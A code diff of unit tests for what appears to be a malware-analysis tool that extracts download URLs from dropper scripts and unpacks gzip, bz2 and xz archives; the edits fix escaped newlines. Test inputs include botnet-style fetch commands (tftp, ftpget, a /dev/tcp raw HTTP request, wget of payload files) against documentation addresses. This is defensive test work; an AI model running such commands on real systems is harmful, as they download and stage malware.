@@ -113,15 +113,15 @@ class Deobfuscate(unittest.TestCase):
 
     def test_tftp_ftpget_and_dev_tcp_downloads(self):
         r = self.run_it("tftp 192.0.2.5 -c get mips.bin\nftpget -v -u a -p a -P 2121 192.0.2.6 loc.arm rem.arm\n"
-                        "exec 3<>/dev/tcp/192.0.2.7/8080; echo -e 'GET /p.x86 HTTP/1.0\\r\\n' >&3\n"
+                        "exec 3<>/dev/tcp/192.0.2.7/8080; echo -e 'GET /p.x86 HTTP/1.0\\r\n' >&3\n"
                         "wget 192.0.2.8/noscheme.sh\n")
         self.assertEqual([d["url"] for d in r["downloads"]],
                          ["tftp://192.0.2.5/mips.bin", "ftp://192.0.2.6:2121/rem.arm", "http://192.0.2.7:8080/p.x86",
                           "http://192.0.2.8/noscheme.sh"])
 
     def test_bare_two_label_domain_downloads(self):
-        r = self.run_it("wget example.com/payload\\nwget sub.example.com/payload\\n"
-                        "wget 198.51.100.5/payload\\nwget https://example.com/explicit\\n")
+        r = self.run_it("wget example.com/payload\nwget sub.example.com/payload\n"
+                        "wget 198.51.100.5/payload\nwget https://example.com/explicit\n")
         self.assertEqual([d["url"] for d in r["downloads"]], [
             "http://example.com/payload", "http://sub.example.com/payload",
             "http://198.51.100.5/payload", "https://example.com/explicit",
@@ -159,7 +159,7 @@ class Unpack(unittest.TestCase):
             self.assertEqual((r["format"], [d for _, d in r["files"]]), (fmt, [sh]))
 
     def test_truncated_compressed_streams_are_not_treated_as_complete(self):
-        payload = b"#!/bin/sh\\necho this payload must not be treated as complete\\n"
+        payload = b"#!/bin/sh\necho this payload must not be treated as complete\n"
         for packed in (gzip.compress(payload), bz2.compress(payload), lzma.compress(payload)):
             with self.subTest(format=archivelook.kind(packed)):
                 result = archivelook.unpack(packed[:-4])
@@ -167,7 +167,7 @@ class Unpack(unittest.TestCase):
                 self.assertTrue(any("incomplete" in note for note in result["notes"]))
 
     def test_concatenated_compressed_members_are_all_unpacked(self):
-        first, second = b"first member\\n", b"second member\\n"
+        first, second = b"first member\n", b"second member\n"
         for pack, name in ((gzip.compress, "(gunzipped)"), (bz2.compress, "(bunzipped)"),
                            (lzma.compress, "(unxz)")):
             with self.subTest(member=name):
